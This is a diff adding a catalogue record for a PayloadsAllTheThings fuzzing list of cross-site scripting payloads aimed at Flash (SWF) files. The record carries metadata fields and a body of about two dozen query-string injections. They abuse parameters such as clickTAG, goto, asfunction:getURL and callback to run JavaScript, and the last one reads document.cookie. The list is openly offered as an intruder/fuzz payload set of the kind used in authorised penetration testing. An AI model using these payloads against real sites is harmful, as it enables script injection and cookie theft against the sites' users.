@@ -1,0 +1,18 @@
+id: patt/XSS Injection/Intruders/xss_swf_fuzz.txt
+title: Xss Swf Fuzz
+category: Payloads
+tool: null
+vuln_class: XSS Injection
+tags:
+- patt
+- xss-injection
+source_repo: PayloadsAllTheThings
+source_path: XSS Injection/Intruders/xss_swf_fuzz.txt
+source_url: https://github.com/swisskyrepo/PayloadsAllTheThings/blob/master/XSS%20Injection/Intruders/xss_swf_fuzz.txt
+source_license: MIT
+upstream_hash: bf80fdf32257dcaa379cac994264d0e23e7db1e1ddf86f0bb6d5685aaeed9a02
+ingest_hash: 1a43f3060f73bed6b38dfa5d1567842e6b0679d72d1cb89b96536af8fe25b6ed
+canonical: false
+flagged_for_review: false
+pending_upstream_hash: ''
+body_md: "#getURL,javascript:alert(1)\",\n#goto,javascript:alert(1)\",\t\n?javascript:alert(1)\",\n?alert(1)\",\n?getURL(javascript:alert(1))\",\n?asfunction:getURL,javascript:alert(1)//\",\n?getURL,javascript:alert(1)\",\n?goto,javascript:alert(1)\",\t\t\n?clickTAG=javascript:alert(1)\",\n?url=javascript:alert(1)\",\n?clickTAG=javascript:alert(1)&TargetAS=\",\n?TargetAS=javascript:alert(1)\",\n?skinName=asfunction:getURL,javascript:alert(1)//\",\n?baseurl=asfunction:getURL,javascript:alert(1)//\",\n?base=javascript:alert(0)\",                \n?onend=javascript:alert(1)//\",\n?userDefined=');function someFunction(a){}alert(1)//\",        \n?URI=javascript:alert(1)\",\n?callback=javascript:alert(1)\",\n?getURLValue=javascript:alert(1)\",\n?goto=javascript:alert(1)\",\n?pg=javascript:alert(1)\",\n?page=javascript:alert(1)\"\n?playerready=alert(document.cookie)"
